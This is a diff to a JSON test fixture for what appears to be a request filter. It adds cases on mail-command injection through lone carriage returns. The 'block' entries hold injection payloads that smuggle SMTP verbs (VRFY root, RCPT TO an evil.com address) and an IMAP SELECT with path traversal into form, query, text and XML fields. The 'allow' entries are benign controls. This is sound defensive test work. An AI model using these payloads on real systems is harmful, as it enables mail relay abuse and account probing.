@@ -140,6 +140,90 @@
         "Content-Type": "application/x-www-form-urlencoded"
       },
       "note": "ordinary subject line"
+    },
+    {
+      "id": "mail-a9",
+      "expect": "block",
+      "method": "GET",
+      "path": "/feedback?from=guest%40example.com%0dVRFY+root",
+      "note": "lone CR then VRFY verb via query parameter"
+    },
+    {
+      "id": "mail-a10",
+      "expect": "block",
+      "method": "POST",
+      "path": "/contact",
+      "body": "email=victim%40example.com%0dRCPT+TO%3Aattacker%40evil.com",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "lone CR before RCPT TO in a form value"
+    },
+    {
+      "id": "mail-a11",
+      "expect": "block",
+      "method": "POST",
+      "path": "/webmail",
+      "body": "folder=INBOX%0dA001+SELECT+%22..%2F..%2Fetc%22",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "IMAP tagged SELECT behind a lone CR"
+    },
+    {
+      "id": "mail-a12",
+      "expect": "block",
+      "method": "POST",
+      "path": "/notes",
+      "body": "Order note.\rRCPT TO: list@example.com\r",
+      "headers": {
+        "Content-Type": "text/plain"
+      },
+      "note": "plain text body with lone CR line endings carrying an SMTP line"
+    },
+    {
+      "id": "mail-a13",
+      "expect": "block",
+      "method": "POST",
+      "path": "/api/orders",
+      "body": "<r t=\"note&#13;RCPT TO: list@example.com\"/>",
+      "headers": {
+        "Content-Type": "application/xml"
+      },
+      "note": "XML attribute with a character-reference CR before RCPT TO"
+    },
+    {
+      "id": "mail-b6",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/contact",
+      "body": "message=Line+one+about+tomorrow%27s+meeting.%0dLine+two+confirms+the+time.",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "multi-line message body with lone CR line endings"
+    },
+    {
+      "id": "mail-b7",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/contact",
+      "body": "address=PO+Box+123%0dC%2FO+John+Smith",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "mailing address with a lone CR line ending"
+    },
+    {
+      "id": "mail-b8",
+      "expect": "allow",
+      "method": "POST",
+      "path": "/notes",
+      "body": "essay=Compare+SMTP+and+IMAP+protocols+for+our+class.%0dBoth+are+older+than+HTTP.",
+      "headers": {
+        "Content-Type": "application/x-www-form-urlencoded"
+      },
+      "note": "protocol names in prose with lone CR line endings"
     }
   ]
 }
